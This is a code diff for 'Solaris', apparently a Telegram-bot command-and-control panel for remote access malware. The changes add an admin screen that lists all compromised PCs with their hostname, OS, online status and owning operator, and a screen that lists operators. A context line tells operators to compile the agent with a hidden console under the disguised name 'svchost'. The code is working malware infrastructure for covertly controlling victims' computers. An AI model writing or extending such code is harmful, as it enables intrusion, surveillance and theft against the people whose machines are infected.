@@ -67,7 +67,7 @@ async def _m(a=False):
     kb.button(text="Настройки", callback_data="menu:settings")
     kb.button(text="Утилиты", callback_data="menu:utils")
     kb.button(text="Инфо", callback_data="menu:info")
-    if a: kb.button(text="Админка", callback_data="admin:main")
+    if a: kb.button(text="Админка (Все ПК)", callback_data="admin:main")
     kb.adjust(2, 2, 2, 1 if a else 2)
     return kb.as_markup()
 
@@ -210,7 +210,7 @@ async def _send_welcome(msg: Message, is_callback=False):
     text = (
         "Solaris\n\n"
         "Добро пожаловать в панель управления.\n"
-        "Твой статус: Оператор\n\n"
+        f"Твой статус: {'Администратор' if op['role'] == 'admin' else 'Оператор'}\n\n"
         "Owner: @Adruan\n"
         "News: Канал\n\n"
         "Выбери действие ниже:"
@@ -266,6 +266,49 @@ async def _c_connect(c: CallbackQuery):
                 f"Собери на Windows:\n"
                 f"<code>pyinstaller --onefile --noconsole --name svchost {file_path.name}</code>"
     )
+
+# ─── АДМИНКА (ГЛОБАЛЬНЫЙ СПИСОК ПК) ──────────────────────────────────────
+@dp.callback_query(F.data == "admin:main")
+async def _admin_main(c: CallbackQuery):
+    op = await _o(c.from_user.id)
+    if not op or op["role"] != "admin":
+        await c.answer("Нет доступа", show_alert=True); return
+    
+    async with aiosqlite.connect(DB) as db:
+        db.row_factory = aiosqlite.Row
+        cur = await db.execute("SELECT * FROM agents ORDER BY last_seen DESC")
+        ag = [dict(r) for r in await cur.fetchall()]
+        
+    kb = InlineKeyboardBuilder()
+    l = ["Админка: Все ПК\n"]
+    for i, a in enumerate(ag, 1):
+        st = "Online" if (time.time() - a["last_seen"]) < 90 else "Offline"
+        l.append(f"{i}. {st} | {a['hostname']} - {a['os']}\n   (Владелец: {a['operator_id']})")
+        kb.button(text=f"{i}. {a['hostname']} ({a['operator_id']})", callback_data=f"agent:{a['agent_key']}")
+        
+    kb.button(text="Список операторов", callback_data="admin:ops")
+    kb.button(text="Назад", callback_data="menu:main")
+    kb.adjust(1)
+    
+    await c.message.edit_text("\n".join(l) if ag else "ПК не найдены.", reply_markup=kb.as_markup())
+    await c.answer()
+
+@dp.callback_query(F.data == "admin:ops")
+async def _admin_ops(c: CallbackQuery):
+    op = await _o(c.from_user.id)
+    if not op or op["role"] != "admin": return
+    
+    async with aiosqlite.connect(DB) as db:
+        db.row_factory = aiosqlite.Row
+        cur = await db.execute("SELECT * FROM operators")
+        rows = await cur.fetchall()
+    
+    t = "Список операторов:\n\n"
+    for r in rows:
+        t += f"ID: {r['user_id']} | @{r['username']} | {r['role']}\n"
+        
+    await c.message.edit_text(t, reply_markup=InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="Назад", callback_data="admin:main")]]))
+    await c.answer()
 
 # ─── УТИЛИТЫ ─────────────────────────────────────────────────────────────
 @dp.callback_query(F.data == "menu:utils")
@@ -355,36 +398,6 @@ async def _setval(m: Message):
         await db.commit()
     await m.answer("Сохранено.")
 
-# ─── АДМИНКА ─────────────────────────────────────────────────────────────
-@dp.callback_query(F.data == "admin:main")
-async def _admin(c: CallbackQuery):
-    op = await _o(c.from_user.id)
-    if not op or op["role"] != "admin":
-        await c.answer("Нет доступа", show_alert=True); return
-    
-    kb = InlineKeyboardBuilder()
-    kb.button(text="Список операторов", callback_data="admin:ops")
-    kb.button(text="Назад", callback_data="menu:main")
-    await c.message.edit_text("Админка", reply_markup=kb.as_markup())
-    await c.answer()
-
-@dp.callback_query(F.data == "admin:ops")
-async def _admin_ops(c: CallbackQuery):
-    op = await _o(c.from_user.id)
-    if not op or op["role"] != "admin": return
-    
-    async with aiosqlite.connect(DB) as db:
-        db.row_factory = aiosqlite.Row
-        cur = await db.execute("SELECT * FROM operators")
-        rows = await cur.fetchall()
-    
-    t = "Операторы:\n\n"
-    for r in rows:
-        t += f"ID: {r['user_id']} | @{r['username']} | {r['role']}\n"
-        
-    await c.message.edit_text(t, reply_markup=InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="Назад", callback_data="admin:main")]]))
-    await c.answer()
-
 # ─── АГЕНТЫ И КОМАНДЫ (ОСНОВА) ───────────────────────────────────────────
 @dp.callback_query(F.data == "menu:agents")
 async def _ca(c: CallbackQuery):
@@ -392,10 +405,10 @@ async def _ca(c: CallbackQuery):
     if not op: await c.answer("No access"); return
     async with aiosqlite.connect(DB) as db:
         db.row_factory = aiosqlite.Row
-        cur = await db.execute("SELECT * FROM agents ORDER BY last_seen DESC") if op["role"] == "admin" else await db.execute("SELECT * FROM agents WHERE operator_id=? ORDER BY last_seen DESC", (c.from_user.id,))
+        cur = await db.execute("SELECT * FROM agents WHERE operator_id=? ORDER BY last_seen DESC", (c.from_user.id,))
         ag = [dict(r) for r in await cur.fetchall()]
     kb = InlineKeyboardBuilder()
-    l = ["Список агентов\n"]
+    l = ["Мои агенты\n"]
     for i, a in enumerate(ag, 1):
         st = "Online" if (time.time() - a["last_seen"]) < 90 else "Offline"
         l.append(f"{i}. {st} | {a['hostname']} - {a['os']}")
@@ -412,7 +425,7 @@ async def _cag(c: CallbackQuery):
     async with aiosqlite.connect(DB) as db:
         db.row_factory = aiosqlite.Row; cur = await db.execute("SELECT * FROM agents WHERE agent_key=?", (k,)); a = await cur.fetchone()
     if not a: await c.answer("Not found"); return
-    await c.message.edit_text(f"{a['hostname']}\nKey: <code>{k}</code>\nOS: {a['os']}\nIP: {a['ip']}", reply_markup=await _ac(k))
+    await c.message.edit_text(f"{a['hostname']}\nKey: <code>{k}</code>\nOS: {a['os']}\nIP: {a['ip']}\nOwner ID: {a['operator_id']}", reply_markup=await _ac(k))
     await c.answer()
 
 @dp.callback_query(F.data.startswith("cmd:"))
